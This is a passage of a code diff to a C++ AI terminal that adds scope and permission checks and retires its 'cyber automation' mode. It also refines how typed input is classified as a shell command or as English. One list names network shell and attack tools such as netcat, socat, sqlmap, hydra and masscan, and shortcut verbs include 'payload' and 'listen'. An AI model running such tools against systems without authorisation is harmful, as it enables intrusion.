+            if (i > 0) out += ", ";
+            out += scopeTargets[i];
+        }
+        return out;
+    }
+
+    bool ValidateCommandScope(const std::string& cmd, std::string& reason) {
+        auto state = ipcClient.CheckScope(cmd);
+        if (!state.success) { reason = state.error; return false; }
+        ApplySession(state);
+        reason = state.reason;
+        return state.allowed;
+    }
+
+    bool AllowOpaqueOperation(const std::string& operation) {
+        auto state = ipcClient.CheckOperation("unconfined", operation);
+        if (!state.success || !state.allowed) {
+            std::cerr << "Operation blocked: " << (state.success ? state.reason : state.error) << "\n";
+            return false;
+        }
+        ApplySession(state);
+        return true;
+    }
+
+    bool AllowPipelineCommand(const std::string& command) {
+        if (!BlastRadiusGate(command)) return false;
+        std::string reason;
+        if (!ValidateCommandScope(command, reason)) {
+            std::cerr << "Command blocked: " << reason << "\n";
+            return false;
+        }
+        return true;
+    }
 
     void CheckForUpdatesAsync() {
         std::thread([]() {
@@ -1923,6 +2258,7 @@ private:
                                 if (endVer != std::string::npos) {
                                     std::string cachedVer = content.substr(verPos + 18, endVer - verPos - 18);
                                     if (!cachedVer.empty() && neuroshell::version::IsNewerRelease(cachedVer)) {
+                                        std::lock_guard<std::mutex> guard(g_update_mutex);
                                         g_remote_version = cachedVer;
                                         g_update_available.store(true);
                                     }
@@ -1933,11 +2269,14 @@ private:
                 }
 
                 if (shouldCheck) {
+                    // This thread owns its IPC connection. Never start a daemon
+                    // or inherit a stale grant for an automatic network probe.
+                    if (!UpdateCheckAllowed()) return;
 #if defined(_WIN32)
-                    std::string apiCmd = "powershell -NoProfile -Command \"try { (Invoke-RestMethod -Uri 'https://api.github.com/repos/abneeshsingh21/neuroshell/releases/latest' -TimeoutSec 3).tag_name } catch {}\"";
+                    std::string apiCmd = "powershell -NoProfile -Command \"try { (Invoke-RestMethod -Uri 'https://api.github.com/repos/ASWorks-Studios/neuroshell/releases/latest' -TimeoutSec 3).tag_name } catch {}\"";
                     FILE* pipe = _popen(apiCmd.c_str(), "r");
 #else
-                    std::string apiCmd = "curl -s -m 3 https://api.github.com/repos/abneeshsingh21/neuroshell/releases/latest | grep '\"tag_name\":' | sed -E 's/.*\"([^\"]+)\".*/\\1/'";
+                    std::string apiCmd = "curl -s -m 3 https://api.github.com/repos/ASWorks-Studios/neuroshell/releases/latest | grep '\"tag_name\":' | sed -E 's/.*\"([^\"]+)\".*/\\1/'";
                     FILE* pipe = popen(apiCmd.c_str(), "r");
 #endif
                     if (pipe) {
@@ -1954,11 +2293,14 @@ private:
                         pclose(pipe);
 #endif
                         if (!tag.empty()) {
+                            // Planning/scope may have changed during the lookup.
+                            if (!UpdateCheckAllowed()) return;
                             long long now = std::chrono::duration_cast<std::chrono::seconds>(std::chrono::system_clock::now().time_since_epoch()).count();
                             fs::create_directories(cachePath.parent_path());
                             std::ofstream out(cachePath);
                             out << "{\"last_check\":" << now << ",\"latest_version\":\"" << tag << "\"}";
                             if (neuroshell::version::IsNewerRelease(tag)) {
+                                std::lock_guard<std::mutex> guard(g_update_mutex);
                                 g_remote_version = tag;
                                 g_update_available.store(true);
                             }
@@ -1970,20 +2312,78 @@ private:
     }
 
 public:
-    EnterpriseTerminalHost() {
-        PlatformTerminal::SetTitle(std::string("NeuroShell v") + NEUROSHELL_VERSION + " — Enterprise Flagship AI Terminal");
+    static bool IsRetiredPythonPlugin(std::string input) {
+        std::transform(input.begin(), input.end(), input.begin(), [](unsigned char c) { return static_cast<char>(std::tolower(c)); });
+        std::istringstream words(input);
+        std::string first;
+        words >> first;
+        return first == "/plugin" || first == "/plugins";
+    }
+
+    static bool IsRetiredSchedule(std::string input) {
+        std::transform(input.begin(), input.end(), input.begin(), [](unsigned char c) { return static_cast<char>(std::tolower(c)); });
+        std::istringstream words(input);
+        std::string first, second;
+        words >> first >> second;
+        if (first == "schedule" || first == "/schedule" || first == "/workflow") return true;
+        if (first != "every" || second.empty()) return false;
+        if (second == "day" || second == "monday" || second == "tuesday" || second == "wednesday" ||
+            second == "thursday" || second == "friday" || second == "saturday" || second == "sunday") return true;
+        return std::all_of(second.begin(), second.end(), [](unsigned char c) { return c >= '0' && c <= '9'; });
+    }
+
+    static bool IsRetiredAuxiliaryAPI(std::string input) {
+        std::transform(input.begin(), input.end(), input.begin(), [](unsigned char c) { return static_cast<char>(std::tolower(c)); });
+        std::istringstream words(input);
+        std::string first, second;
+        words >> first >> second;
+        return first == "/api" || (first == "api" &&
+            (second == "start" || second == "stop" || second == "restart" || second == "status")) ||
+            (second == "api" && (first == "start" || first == "stop" || first == "restart"));
+    }
+
+    static std::string LocalInformationCommand(std::string input) {
+        const auto start = input.find_first_not_of(" \t\r\n");
+        if (start == std::string::npos) return "";
+        input = input.substr(start, input.find_last_not_of(" \t\r\n") - start + 1);
+        std::transform(input.begin(), input.end(), input.begin(), [](unsigned char c) { return static_cast<char>(std::tolower(c)); });
+        if (input == "/" || input == "/?" || input == "/help" || input == "help") return "help";
+        if (input == "/status" || input == "/doctor" || input == "/health") return "status";
+        if (input == "run" || input == "/run") return "run";
+        return "";
+    }
+
+    bool ShowLocalInformation(const std::string& kind) {
+        if (kind == "help") HandleSlashCommand("/help");
+        else if (kind == "run") HandleRunCodeCommand("run");
+        else if (kind == "status") return HandleStatusCommand();
+        else return false;
+        return true;
+    }
+
+    static bool UpdateCheckAllowed() {
+        NeuroShell::IPC::NeuroIPCClient client;
+        auto state = client.CheckOperation("unconfined", "Automatic release lookup through configured network tools");
+        return state.success && state.allowed;
+    }
+
+    explicit EnterpriseTerminalHost(bool startServices = true) {
         fs::path cur = fs::current_path();
         tabs.push_back({1, cur.filename().string(), cur.string()});
+        // Embedded command sessions need stateful dispatch without taking over
+        // a terminal, shared-memory rings or background service ownership.
+        if (!startServices) return;
+        PlatformTerminal::SetTitle(std::string("NeuroShell v") + NEUROSHELL_VERSION);
         shmRing.initialize_as_host();
         shmStreamRing.initialize_as_host(); // token-stream ring (daemon → host)
-        LoadConfig();
         LoadHistory();
         NeuroShell::Daemon::DaemonManager::EnsureDaemonRunningAsync(ipcClient);
         CheckForUpdatesAsync();
     }
 
     void SetCyberMode(bool cyber) {
-        isCyberEdition = cyber;
+        if (cyber) { std::cerr << "Cyber automation is retired.\n"; return; }
+        LoadSession("standard");
     }
 
     // Cryptographically verified self-update (v5.9+).
@@ -1999,6 +2399,7 @@ public:
         neuroshell::update::InstallResult res = neuroshell::update::UpdateInstaller::Run();
 
         if (res.ok) {
+            std::lock_guard<std::mutex> guard(g_update_mutex);
             g_update_available.store(false);
             g_remote_version = "";
             fs::path cachePath = PlatformFS::GetHomeDir() / ".neuroshell" / "update_cache.json";
@@ -2010,7 +2411,7 @@ public:
             std::cout << "  " << C_MUTED << "Please restart your terminal to activate the new version." << C_RESET << "\n\n";
         } else {
             std::cout << "  " << C_RED << "❌ Update not installed: " << res.message << C_RESET << "\n";
-            std::cout << "  " << C_MUTED << "You can update manually from https://github.com/abneeshsingh21/neuroshell/releases" << C_RESET << "\n\n";
+            std::cout << "  " << C_MUTED << "You can update manually from https://github.com/ASWorks-Studios/neuroshell/releases" << C_RESET << "\n\n";
         }
     }
 
@@ -2222,8 +2623,9 @@ public:
             std::cout << "  " << C_MUTED << "⎌ Undo point saved (" << snap.files
                       << (snap.files == 1 ? " file, " : " files, ") << HumanBytes(snap.bytes)
                       << (snap.copied_bytes == 0 && snap.bytes > 0 ? ", reflinked" : "")
-                      << ") — type 'undo' to revert." << C_RESET << "\n";
-        } else if (snap.status == neuroshell::SnapshotStatus::SkippedTooLarge) {
+                      << ") — 'undo' restores these recorded files, not other effects." << C_RESET << "\n";
+        } else if (snap.status == neuroshell::SnapshotStatus::SkippedTooLarge ||
+                   snap.status == neuroshell::SnapshotStatus::Failed) {
             std::cout << "  " << C_MUTED << "⎌ No undo point: " << snap.reason << "." << C_RESET << "\n";
         }
     }
@@ -2320,74 +2722,31 @@ public:
                   << C_RESET << "\n\n";
     }
 
-    fs::path GetConfigPath() {
-        return PlatformFS::GetHomeDir() / ".neuroshell" / "config.toml";
-    }
-
     fs::path GetHistoryPath() {
         return PlatformFS::GetHomeDir() / ".neuroshell" / "history.txt";
     }
 
-    void LoadConfig() {
-        fs::path configPath = GetConfigPath();
-        if (!fs::exists(configPath)) return;
-
-        std::ifstream f(configPath);
-        std::string line;
-        while (std::getline(f, line)) {
-            if (line.find("provider = ") != std::string::npos) {
-                size_t q1 = line.find("\"");
-                size_t q2 = line.rfind("\"");
-                if (q1 != std::string::npos && q2 > q1) activeProvider = line.substr(q1 + 1, q2 - q1 - 1);
-            }
-            if (line.find("model = ") != std::string::npos) {
-                size_t q1 = line.find("\"");
-                size_t q2 = line.rfind("\"");
-                if (q1 != std::string::npos && q2 > q1) activeModel = line.substr(q1 + 1, q2 - q1 - 1);
-            }
+    bool LoadConfig() {
+        if (!NeuroShell::Daemon::DaemonManager::EnsureDaemonRunningSync(ipcClient)) {
+            std::cerr << "Python settings service unavailable\n"; return false;
         }
+        auto result = ipcClient.Settings();
+        if (!result.success) { std::cerr << result.error << "\n"; return false; }
+        settings = std::move(result);
+        activeProvider = settings.provider;
+        activeModel = settings.model;
+        return true;
     }
 
-    void SaveConfig(const std::string& provider, const std::string& model, const std::string& apiKey = "") {
-        activeProvider = provider;
-        activeModel = model;
-
-        fs::path configPath = GetConfigPath();
-        fs::create_directories(configPath.parent_path());
-
-        std::ofstream f(configPath);
-        f << "# NeuroShell Configuration\n[llm]\nprovider = \"" << provider << "\"\nmodel = \"" << model << "\"\ntemperature = 0.2\n\n";
-
-        if (!apiKey.empty()) {
-            // Secure-by-default: store the API key in the OS credential vault
-            // (Keychain / DPAPI / Secret Service), never in a plaintext file.
-            std::string vaultKey = provider + "_api_key";
-            if (neuroshell::OSVault::StoreSecret(vaultKey, apiKey)) {
-                f << "[secrets]\n# API key stored securely in the OS credential vault\n"
-                  << provider << "_api_key_ref = \"os-vault:" << vaultKey << "\"\n";
-            } else {
-                // Vault unavailable (e.g. headless Linux without secret-tool):
-                // fall back to file storage but lock down permissions.
-                f << "[secrets]\n" << provider << "_api_key = \"" << apiKey << "\"\n";
-                f.flush();
-#if defined(NEUROSHELL_PLATFORM_POSIX)
-                chmod(configPath.string().c_str(), 0600);
-#endif
-                std::cout << "  " << C_YELLOW
-                          << "⚠️ OS credential vault unavailable — key stored in "
-                          << configPath.string() << " (permissions restricted to 0600)."
-                          << C_RESET << "\n";
-            }
-        }
-
-#if defined(NEUROSHELL_PLATFORM_POSIX)
-        chmod(configPath.string().c_str(), 0600);
-#endif
+    bool SaveConfig(const std::string& provider, const std::string& model, const std::string& apiKey = "") {
+        auto result = ipcClient.Settings(provider, model, apiKey, settings.revision);
+        if (!result.success) { std::cerr << result.error << "\n"; return false; }
+        settings = std::move(result);
+        activeProvider = settings.provider;
+        activeModel = settings.model;
+        return true;
     }
 
-    // Phase 3 (v5.11): history now lives in the SQLite+FTS5 store shared
-    // with the Python daemon. The flat file remains as (a) the source for a
-    // one-time migration and (b) the fallback when SQLite is unavailable.
     void LoadHistory() {
         fs::path dbPath = PlatformFS::GetHomeDir() / ".neuroshell" / "history.db";
         if (historyDb.Open(dbPath)) {
@@ -2438,14 +2797,17 @@ public:
 
     void PrintBanner() {
         if (isCyberEdition) {
-            std::cout << "\n  " << C_BOLD << C_GREEN << "⌬ " << C_BOLD << C_WHITE << "NeuroShell " << C_BOLD << C_GREEN << "CYBER EDITION" << C_RESET << "\n";
-            std::cout << "  " << C_MUTED << "Transparent WSL2 Kali Engine • Scope Guard Active • Type plain English or /help" << C_RESET << "\n";
+            std::cout << "\n  " << C_BOLD << C_GREEN << "⌬ " << C_BOLD << C_WHITE << "NeuroShell " << C_BOLD << C_GREEN << "RESTRICTED SESSION" << C_RESET << "\n";
+            std::cout << "  " << C_MUTED << "Legacy scope profile preserved • Cyber automation retired • /help" << C_RESET << "\n";
         } else {
             std::cout << "\n  " << C_BOLD << C_CYAN << "⌬ " << C_BOLD << C_WHITE << "NeuroShell" << C_RESET << "\n";
             std::cout << "  " << C_MUTED << "Type plain English or press [F1] for Command Palette • /help for commands" << C_RESET << "\n";
         }
-        if (g_update_available.load() && !g_remote_version.empty()) {
-            std::cout << "  " << C_BOLD << C_YELLOW << "✨ Update available: " << C_RESET << C_WHITE << "v" << NEUROSHELL_VERSION << " → v" << g_remote_version << C_RESET << C_MUTED << " • Type /update to upgrade in 1-click" << C_RESET << "\n";
+        {
+            std::lock_guard<std::mutex> guard(g_update_mutex);
+            if (g_update_available.load() && !g_remote_version.empty()) {
+                std::cout << "  " << C_BOLD << C_YELLOW << "✨ Update available: " << C_RESET << C_WHITE << "v" << NEUROSHELL_VERSION << " → v" << g_remote_version << C_RESET << C_MUTED << " • Type /update to upgrade in 1-click" << C_RESET << "\n";
+            }
         }
         std::cout << "\n";
     }
@@ -2487,39 +2849,80 @@ public:
     // Interactive Character-by-Character Line Editor
     // ═══════════════════════════════════════════════════════
 
-    std::string ReadLine(const std::string& promptPrefix) {
-        std::string buffer = "";
+    std::string ReadLine(const std::string& promptPrefix, const std::string& initialBuffer = "") {
+        std::string buffer = initialBuffer;
         std::string ghostSuggestion = "";
-        int cursorPos = 0;
+        int cursorPos = static_cast<int>(buffer.length());
         int localHistIdx = (int)history.size();
+        int prevCursorRow = 0;
+        int prevEndRow = 0;
 
-        auto Redraw = [&]() {
-            ghostSuggestion = (cursorPos == (int)buffer.length()) ? predictor.GetSuggestion(buffer) : "";
+        auto Redraw = [&](bool showGhost = true) {
+            const int cols = std::max(20, PlatformTerminal::GetWindowColumns());
+            ghostSuggestion = (showGhost && cursorPos == (int)buffer.length()) ? predictor.GetSuggestion(buffer) : "";
+            std::string highlighted = highlighter.Highlight(buffer);
+            const int dangerCols = (highlighted.find(" DANGER ") != std::string::npos) ? 9 : 0;
 
-            std::cout << "\r\033[2K" << promptPrefix;
-            std::cout << highlighter.Highlight(buffer);
-
+            if (prevCursorRow > 0) {
+                std::cout << "\033[" << prevCursorRow << "A";
+            }
+            std::cout << "\r\033[J" << promptPrefix << highlighted;
             if (!ghostSuggestion.empty()) {
                 std::cout << C_GHOST << ghostSuggestion << C_RESET;
             }
 
-            int tailOffset = (int)buffer.length() - cursorPos + (int)ghostSuggestion.length();
-            if (tailOffset > 0) {
-                std::cout << "\033[" << tailOffset << "D";
+            const int promptCols = VisibleDisplayWidth(promptPrefix) + dangerCols;
+            const int bufCols = VisibleDisplayWidth(buffer);
+            const int cursorCols = VisibleDisplayWidth(buffer.substr(0, static_cast<size_t>(cursorPos)));
+            const int ghostCols = VisibleDisplayWidth(ghostSuggestion);
+            const int totalCols = promptCols + bufCols + ghostCols;
+            const int endRow = (totalCols > 0) ? ((totalCols - 1) / cols) : 0;
+
+            const int targetTotal = promptCols + cursorCols;
+            int curRow = targetTotal / cols;
+            int curCol = targetTotal % cols;
+            if (targetTotal > 0 && targetTotal == totalCols && (totalCols % cols) == 0) {
+                curRow = endRow;
+                curCol = cols - 1;
             }
+
+            // When ghost text exists or cursor isn't at buffer end, reposition accurately across wrapped rows
+            if (cursorPos != (int)buffer.length() || !ghostSuggestion.empty() || (totalCols > 0 && (totalCols % cols) == 0)) {
+                if (endRow > curRow) {
+                    std::cout << "\033[" << (endRow - curRow) << "A";
+                }
+                std::cout << "\r";
+                if (curCol > 0) {
+                    std::cout << "\033[" << curCol << "C";
+                }
+            }
+            prevCursorRow = curRow;
+            prevEndRow = endRow;
             std::cout.flush();
         };
 
-        Redraw();
+        Redraw(initialBuffer.empty());
 
         while (true) {
             KeyEvent ev = terminal.ReadKey();
+            if (ev.code == KeyCode::Unknown) {
+                continue;
+            }
 
             if (ev.code == KeyCode::Enter) {
+                if (!ghostSuggestion.empty()) {
+                    Redraw(false);
+                }
+                if (prevEndRow > prevCursorRow) {
+                    std::cout << "\033[" << (prevEndRow - prevCursorRow) << "B";
+                }
                 std::cout << "\n";
                 break;
             }
             if (ev.code == KeyCode::Ctrl_C) {
+                if (prevEndRow > prevCursorRow) {
+                    std::cout << "\033[" << (prevEndRow - prevCursorRow) << "B";
+                }
                 std::cout << C_MUTED << " ^C\n" << C_RESET;
                 return "";
             }
@@ -2864,7 +3267,8 @@ public:
         return selected;
     }
 
-    std::string PromptMasked(const std::string& promptText) {
+    std::string PromptMasked(const std::string& promptText, bool& cancelled) {
+        cancelled = false;
         std::cout << C_CYAN << "  🔑 " << C_BOLD << C_WHITE << promptText << C_RESET << ": ";
         std::string secret = "";
 
@@ -2875,6 +3279,7 @@ public:
                 break;
             } else if (ev.code == KeyCode::Escape || ev.code == KeyCode::Ctrl_C) {
                 std::cout << C_MUTED << " [Cancelled]\n" << C_RESET;
+                cancelled = true;
                 return "";
             } else if (ev.code == KeyCode::Backspace) {
                 if (!secret.empty()) {
@@ -2940,12 +3345,88 @@ public:
         return false;
     }
 
+    static bool IsRunFileShortcut(const std::string& input) {
+        auto split = input.find_first_of(" \t");
+        std::string verb = input.substr(0, split);
+        std::transform(verb.begin(), verb.end(), verb.begin(), [](unsigned char c) { return static_cast<char>(std::tolower(c)); });
+        if (verb != "run" && verb != "/run") return false;
+        if (split == std::string::npos || verb == "/run") return true;
+        // Unquoted English constraints are assessed as part of the whole request.
+        // /run remains the explicit argv form, including arbitrary literal words.
+        static const std::regex constrainedRun(
+            R"nsh(^run[ \t]+("[^"\r\n]+"|'[^'\r\n]+'|[^\s"']+)[ \t]+(with|without|after|before|if|unless|and|in dry-run)\b)nsh",
+            std::regex::icase);
+        if (std::regex_search(input, constrainedRun)) return false;
+        try {
+            auto args = NeuroShell::Python::SplitArguments(input.substr(split));
+            if (args.empty()) return true;
+            auto target = fs::u8path(args[0]);
+            std::error_code ec;
+            if (target.has_extension() || target.has_parent_path() || fs::is_regular_file(target, ec)) return true;
+            // Match extensionless shortcuts against real files, never a guessed command.
+            size_t checked = 0;
+            const auto deadline = std::chrono::steady_clock::now() + std::chrono::milliseconds(20);
+            for (const auto& entry : fs::directory_iterator(".", ec)) {
+                if (++checked > 2000) break;
+                if (std::chrono::steady_clock::now() >= deadline) break;
+                if (entry.is_regular_file(ec) && entry.path().stem() == target) return true;
+            }
+        } catch (const std::invalid_argument&) {
+            return true; // The runner reports malformed argv without model fallback.
+        } catch (const fs::filesystem_error&) {
+            return false;
+        }
+        return false;
+    }
+
+    static std::string NavigationShortcut(const std::string& input) {
+        // Keep aliases exact so conditional English cannot lose its constraints.
+        static const std::regex alias(
+            R"nsh(^[ \t]*(go[ \t]+to|jump[ \t]+to|find[ \t]+dir)[ \t]+("[^"\r\n]+"|'[^'\r\n]+'|[^\s"';|&]+)[ \t]*$)nsh",
+            std::regex::icase);
+        std::smatch match;
+        if (!std::regex_match(input, match, alias)) return "";
+        const auto first = static_cast<char>(std::tolower(static_cast<unsigned char>(match[1].str()[0])));
+        return std::string(first == 'f' ? "f " : "goto ") + match[2].str();
+    }
+
+    static bool IsLocalShortcut(const std::string& text) {
+        const auto start = text.find_first_not_of(" \t\r\n");
+        if (start == std::string::npos) return false;
+        const auto input = text.substr(start);
+        const auto split = input.find_first_of(" \t\r\n");
+        std::string verb = input.substr(0, split);
+        std::transform(verb.begin(), verb.end(), verb.begin(), [](unsigned char c) { return static_cast<char>(std::tolower(c)); });
+        if (verb[0] == '/' && verb.find('/', 1) == std::string::npos) return true;
+        static const std::unordered_set<std::string> commands = {
+            "z", "goto", "f", "mark", "bookmark", "bm", "mk",
+            "mode", "edition", "scope", "target", "targets", "report", "rag", "kb", "cve",
+            "payload", "stage", "listen", "repos", "sandbox"
+        };
+        if (commands.count(verb)) return true;
+        if (!NavigationShortcut(input).empty()) return true;
+        return IsRunFileShortcut(input);
+    }
+
     static bool IsExplicitShellCommand(const std::string& input) {
         std::string lower = input;
-        std::transform(lower.begin(), lower.end(), lower.begin(), ::tolower);
+        std::transform(lower.begin(), lower.end(), lower.begin(), [](unsigned char c) { return static_cast<char>(std::tolower(c)); });
         size_t s = lower.find_first_not_of(" \t\r\n");
         if (s == std::string::npos) return false;
         lower = lower.substr(s);
+
+        // Mentions of flags, cmdlets and paths do not turn English into code.
+        static const std::regex englishStart(
+            R"(^(please\b|could you\b|can you\b|would you\b|explain\b|tell me\b|how (do|can|should)\b|help me\b|do not\b|don't\b|dry[ -]run\b|preview\b|simulate\b|(go|jump)\s+to\b|find (dir|files|folders|directories)\b|start (the|a|my|server|frontend|backend)\b|start\s+(service\s+\S+|\S+\s+service\b)|sort\s+(lines|files|folders|directories|words|processes|by|the|all|my)\b))");
+        if (std::regex_search(lower, englishStart) || lower[0] == '?' || lower.rfind("@ai ", 0) == 0)
+            return false;
+
+        // English file requests can start with names also used by shell builtins.
+        // Keep the preposition outside quoted filenames; raw `copy a b` and
+        // `read -r variable` still belong to the selected interpreter.
+        static const std::regex englishFileRequest(
+            R"nsh(^(read\s+(the\s+)?(contents?\s+of\s+)?file\s+\S|(copy|move|rename)\s+("[^"\r\n]+"|'[^'\r\n]+'|[^\s"';|&]+)\s+to\s+\S))nsh");
+        if (std::regex_search(lower, englishFileRequest)) return false;
 
         // 1. Single token with no spaces: commands like "cmd_that_does_not_exist_123", "ls", "dir", "cls", "pwd"
         if (lower.find(' ') == std::string::npos && lower.find('\t') == std::string::npos) {
@@ -2979,28 +3460,19 @@ public:
             "write-", "clear-", "add-", "copy-", "move-", "rename-", "resolve-", "split-"
         };
         for (const auto& verb : psVerbs) {
-            if (lower.rfind(verb, 0) == 0 || lower.find(" " + verb) != std::string::npos || lower.find("| " + verb) != std::string::npos) {
+            if (lower.rfind(verb, 0) == 0) {
                 return true;
             }
         }
+        static const std::regex commandPositionSyntax(
+            R"(^([a-z]+-[a-z][a-z0-9-]*([\s]|$)|[a-z_][a-z0-9_]*=))");
+        if (std::regex_search(lower, commandPositionSyntax)) return true;
 
         // 3. Shell pipes, redirection, chaining, or PowerShell variables
-        if (lower.find('|') != std::string::npos ||
-            lower.find(';') != std::string::npos ||
-            lower.find('>') != std::string::npos ||
-            lower.find('<') != std::string::npos ||
-            lower.find("&&") != std::string::npos ||
-            lower.find("||") != std::string::npos ||
-            lower.find("$_") != std::string::npos ||
-            (lower.size() > 1 && lower[0] == '$') ||
-            (lower.size() > 1 && lower[0] == '(')) {
-            return true;
-        }
-
-        // 4. Commands with CLI flags: contains " --", " -", or " /"
-        if (lower.find(" --") != std::string::npos ||
-            lower.find(" -") != std::string::npos ||
-            lower.find(" /") != std::string::npos) {
+        if (lower[0] == '$' || lower[0] == '(' || lower[0] == '&' ||
+            lower[0] == '{' || lower[0] == '.' || lower[0] == '/' ||
+            lower[0] == '"' || lower[0] == '\'' || lower[0] == '@' ||
+            (lower.size() > 2 && lower[1] == ':')) {
             return true;
         }
 
@@ -3017,7 +3489,9 @@ public:
             "assoc", "ftype", "ver", "vol", "robocopy", "reg", "sc", "wmic", "gh", "winget",
             "ls", "cat", "grep", "pwd", "rm", "cp", "mv", "touch", "chmod", "chown",
             "export", "source", "kill", "ps", "top", "df", "du", "head", "tail", "less",
-            "more", "which", "xdg-open", "clear", "env", "uptime", "date"
+            "more", "which", "xdg-open", "clear", "env", "uptime", "date", "printf",
+            "if", "for", "while", "function", "case", "return", "exit", "test", "[", "find",
+            "read", "wait", "unset", "alias", "unalias", "exec", "command", "builtin", "trap"
         };
         if (shellBuiltins.count(firstWord)) {
             static const std::unordered_set<std::string> nlSecondWords = {
@@ -3025,6 +3499,41 @@ public:
             };
             std::string secondWord;
             iss >> secondWord;
+            if (firstWord == "find") {
+                const bool hasPathPrefix = !secondWord.empty() && (
+                    secondWord[0] == '.' || secondWord[0] == '/' || secondWord[0] == '~' ||
+                    secondWord[0] == '-' || secondWord[0] == '"' || secondWord[0] == '\'' ||
+                    (secondWord.size() >= 2 && std::isalpha(static_cast<unsigned char>(secondWord[0])) && secondWord[1] == ':') ||
+                    secondWord.find('/') != std::string::npos || secondWord.find('\\') != std::string::npos);
+                const bool hasFindFlag =
+                    lower.find(" -name ") != std::string::npos || lower.find(" -iname ") != std::string::npos ||
+                    lower.find(" -type ") != std::string::npos || lower.find(" -size ") != std::string::npos ||
+                    lower.find(" -mtime ") != std::string::npos || lower.find(" -mmin ") != std::string::npos ||
+                    lower.find(" -maxdepth ") != std::string::npos || lower.find(" -exec ") != std::string::npos ||
+                    lower.find(" -delete") != std::string::npos || lower.find(" -perm ") != std::string::npos ||
+                    lower.find(" /i ") != std::string::npos || lower.find(" /c ") != std::string::npos ||
+                    lower.find(" /n ") != std::string::npos || lower.find(" /v ") != std::string::npos;
+                if (hasFindFlag || hasPathPrefix) {
+                    return true;
+                }
+                return false;
+            }
+            if (firstWord == "kill") {
+                const bool explicitTarget = !secondWord.empty() && (
+                    secondWord[0] == '-' || secondWord[0] == '%' ||
+                    std::isdigit(static_cast<unsigned char>(secondWord[0])) != 0);
+                return explicitTarget;
+            }
+            if (firstWord == "test") {
+                const bool explicitExpr = !secondWord.empty() && (
+                    secondWord[0] == '-' || secondWord[0] == '!' || secondWord[0] == '(' ||
+                    secondWord[0] == '"' || secondWord[0] == '\'' || secondWord[0] == '$');
+                return explicitExpr;
+            }
+            if ((firstWord == "erase" || firstWord == "del") &&
+                (secondWord == "everything" || secondWord == "all")) {
+                return false;
+            }
             if (!secondWord.empty() && nlSecondWords.count(secondWord)) {
                 // E.g. "show the files" or "open my profile" vs "echo the message"
                 if (firstWord != "echo" && firstWord != "start" && firstWord != "explorer") {
@@ -3034,14 +3543,19 @@ public:
             return true;
         }
 
-        // 5. Common developer and system CLI tools
+        // 5. Common developer, network, and security CLI tools
         const std::vector<std::string> tools = {
             "git", "docker", "kubectl", "npm", "pnpm", "yarn", "pip", "python", "python3",
             "node", "cargo", "rustc", "go", "gcc", "g++", "clang", "make", "cmake", "ctest",
             "curl", "wget", "tar", "zip", "unzip", "ssh", "scp", "rsync", "ffmpeg",
             "powershell", "pwsh", "cmd", "bash", "zsh", "sh", "java", "javac", "php", "ruby",
             "pytest", "npx", "bun", "deno", "dotnet", "mvn", "gradle", "flutter", "gh", "winget",
-            "brew", "apt", "apt-get", "dnf", "pacman"
+            "brew", "apt", "apt-get", "dnf", "pacman",
+            "nmap", "ping", "tracert", "traceroute", "nslookup", "dig", "whois", "arp",
+            "nc", "ncat", "netcat", "socat", "gobuster", "ffuf", "nuclei", "nikto",
+            "sqlmap", "wpscan", "subfinder", "amass", "masscan", "whatweb", "wafw00f",
+            "searchsploit", "smbclient", "enum4linux", "tcpdump", "tshark", "mstsc",
+            "wsl", "john", "hashcat", "hydra", "openssl", "net", "ipconfig", "ifconfig", "netstat"
         };
         for (const auto& t : tools) {
             if (firstWord == t) return true;
@@ -3056,10 +3570,11 @@ public:
     }
 
     static bool IsNaturalLanguageQuery(const std::string& input) {
+        if (IsLocalShortcut(input)) return false;
         if (IsExplicitShellCommand(input)) return false;
 
         std::string lower = input;
-        std::transform(lower.begin(), lower.end(), lower.begin(), ::tolower);
+        std::transform(lower.begin(), lower.end(), lower.begin(), [](unsigned char c) { return static_cast<char>(std::tolower(c)); });
         size_t s = lower.find_first_not_of(" \t\r\n");
         if (s == std::string::npos) return false;
         lower = lower.substr(s);
@@ -3081,111 +3596,386 @@ public:
         return (wordCount >= 2);
     }
 
-    std::string TranslateNaturalLanguage(const std::string& input) {
-        std::string lower = input;
-        std::transform(lower.begin(), lower.end(), lower.begin(), ::tolower);
+    static std::string ExtractTargetToken(const std::string& text) {
+        std::istringstream iss(text);
+        std::vector<std::string> tokens;
+        std::string tok;
+        while (iss >> tok) {
+            while (!tok.empty() && (tok.back() == '?' || tok.back() == '!' || tok.back() == ',' || tok.back() == ';')) {
+                tok.pop_back();
+            }
+            if (!tok.empty()) tokens.push_back(tok);
+        }
+        // Look for explicit IPv4, CIDR, URL, or domain token
+        for (const auto& t : tokens) {
+            if (t.rfind("http://", 0) == 0 || t.rfind("https://", 0) == 0 || t == "localhost") {
+                return t;
+            }
+            int dots = 0;
+            bool hasDigit = false;
+            bool validIpChars = true;
+            for (char c : t) {
+                if (c == '.') dots++;
+                else if (std::isdigit(static_cast<unsigned char>(c))) hasDigit = true;
+                else if (c != '/' && c != '-' && c != ':') validIpChars = false;
+            }
+            if (dots == 3 && hasDigit && validIpChars) {
+                return t;
+            }
+        }
+        // Check token after prepositions: on, for, to, against, at, of, from, into
+        for (size_t i = 0; i + 1 < tokens.size(); ++i) {
+            const std::string& p = tokens[i];
+            if (p == "on" || p == "for" || p == "to" || p == "against" || p == "at" || p == "of" || p == "from" || p == "into") {
+                std::string candidate = tokens.back();
+                if (candidate != "network" && candidate != "wifi" && candidate != "lan" &&
+                    candidate != "ports" && candidate != "services" && candidate != "versions") {
+                    return candidate;
+                }
+            }
+        }
+        // Fallback: if last token looks like a hostname (contains a dot)
+        if (!tokens.empty() && tokens.back().find('.') != std::string::npos) {
+            return tokens.back();
+        }
+        return "";
+    }
 
+    std::string ResolveNativeCyberOrNetworkIntent(const std::string& rawInput) const {
+        std::string lower = rawInput;
+        std::transform(lower.begin(), lower.end(), lower.begin(), [](unsigned char c) { return static_cast<char>(std::tolower(c)); });
         size_t first = lower.find_first_not_of(" \t\r\n");
         if (first == std::string::npos) return "";
-        size_t last = lower.find_last_not_of(" \t\r\n");
+        size_t last = lower.find_last_not_of(" \t\r\n?!.");
+        if (last == std::string::npos || last < first) return "";
         lower = lower.substr(first, last - first + 1);
 
-        // Query Python Intelligence IPC Daemon (Dynamically powered by AI model)
-        if (!ipcClient.EnsureConnected()) {
-            NeuroShell::Daemon::DaemonManager::EnsureDaemonRunningSync(ipcClient, 20);
+        // Strip polite / conversational prefixes
+        const std::vector<std::string> prefixes = {
+            "please ", "can you ", "could you ", "would you ", "i want to ", "i need to ",
+            "help me ", "how do i ", "how to ", "run a ", "do a ", "perform a ", "perform ",
